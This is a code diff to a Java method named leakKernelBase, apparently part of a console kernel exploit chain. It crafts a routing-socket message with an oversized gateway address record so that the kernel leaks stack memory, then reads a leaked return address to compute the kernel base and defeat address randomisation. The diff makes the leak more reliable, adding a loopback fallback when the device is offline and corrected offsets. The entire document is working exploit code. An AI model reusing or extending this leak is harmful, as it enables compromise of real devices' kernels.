@@ -649,14 +649,29 @@ private static int[] firstInterfaceAddress() {
 }
 
 private static void leakKernelBase() {
+    final int SOCKADDR_IN_LEN = 16;
     final int DST_LEN = 88;
-    final int AUTHOR = 152 + sockaddrLen(DST_LEN);
+    final int AUTHOR_LEN = 255;
+    /* hdr + dst + gateway, i.e. where the author record starts. */
+    final int AUTHOR = 152 + SOCKADDR_IN_LEN + sockaddrLen(DST_LEN);
     final int MSG_LEN = AUTHOR + 256;
-    final int AUTHOR_INDEX = 6;
-    final int RET_SLOT = 184;
+    /* The kernel copies the gateway record out without validating sin_len
+     * against sizeof(sockaddr_storage), so the oversized record drags kernel
+     * stack (including k_route_output_rtmsg2's return address) into the reply.
+     * The dst record stays a valid 16-byte sockaddr_in so the route lookup
+     * succeeds even when the console has no network at all. */
+    final int GATEWAY = 152 + SOCKADDR_IN_LEN;
+    final int RET_SLOT = AUTHOR + 0x98;
 
     int[] dst = firstInterfaceAddress();
-    if (dst == null) throw new RuntimeException("kaslr: no interface has an address");
+    int ip;
+    if (dst != null) {
+        ip = (dst[3] << 24) | (dst[2] << 16) | (dst[1] << 8) | dst[0];
+    } else {
+        /* offline: no interface address, but loopback is always routable */
+        ip = 0x0100007F; // 127.0.0.1
+        Status.println("kaslr: offline, using 127.0.0.1");
+    }
 
     int fd = socket(AF_ROUTE, SOCK_RAW, 0);
     if (fd < 0) throw new RuntimeException("kaslr: routing socket is gated");
@@ -671,13 +686,14 @@ private static void leakKernelBase() {
     writeU8(msg, 1, (MSG_LEN >>> 8) & 0xFF);
     writeU8(msg, 2, 5);
     writeU8(msg, 3, 0x04);
-    writeU32(msg, 12, 0x41);
+    writeU32(msg, 12, 0x01 | 0x02 | 0x40); // RTA_DST | RTA_GATEWAY | RTA_AUTHOR
     writeU32(msg, 20, 0x1234);
-    writeU8(msg, 152, DST_LEN);
+    writeU8(msg, 152, SOCKADDR_IN_LEN);
     writeU8(msg, 153, AF_INET);
-    int ip = (dst[3] << 24) | (dst[2] << 16) | (dst[1] << 8) | dst[0];
     writeU32(msg, 156, ip);
-    writeU8(msg, AUTHOR + 0, 255);
+    writeU8(msg, GATEWAY + 0, DST_LEN);
+    writeU8(msg, GATEWAY + 1, AF_INET);
+    writeU8(msg, AUTHOR + 0, AUTHOR_LEN);
     writeU8(msg, AUTHOR + 1, AF_INET6);
     if (write(fd, msg, MSG_LEN) < 0) {
         throw new RuntimeException("kaslr: routing socket rejected the request");
@@ -691,27 +707,15 @@ private static void leakKernelBase() {
     }
     if (len <= 0) throw new RuntimeException("kaslr: no routing reply");
 
-    int present = readU32(reply, 12);
-    int cursor = 152;
-    int author = 0;
-    for (int i = 0; i < 8; i++) {
-        if ((present & (1 << i)) == 0) continue;
-        if (cursor + 2 > len) break;
-        if (i == AUTHOR_INDEX) {
-            author = cursor;
-            break;
-        }
-        cursor += sockaddrLen(readU8(reply, cursor));
-    }
-    if (author == 0 || author + 200 > len) {
-        throw new RuntimeException("kaslr: reply carries no author record");
+    if (len < RET_SLOT + 8) {
+        throw new RuntimeException("kaslr: short routing reply (" + len + " bytes)");
     }
 
     long retStatic = off.kaslrRetStatic;
     int retLow16 = off.kaslrRetLow16;
-    long ret = readU64(reply, author + RET_SLOT);
+    long ret = readU64(reply, RET_SLOT);
     if ((ret >>> 32) != 0xFFFFFFFFL || (ret & 0xFFFF) != (retLow16 & 0xFFFF)) {
-        throw new RuntimeException("kaslr: author+" + RET_SLOT + " = 0x" + Long.toHexString(ret) + " is not the expected return address");
+        throw new RuntimeException("kaslr: reply+" + RET_SLOT + " = 0x" + Long.toHexString(ret) + " is not the expected return address (reply len " + len + ")");
     }
 
     kbase = (ret - retStatic);
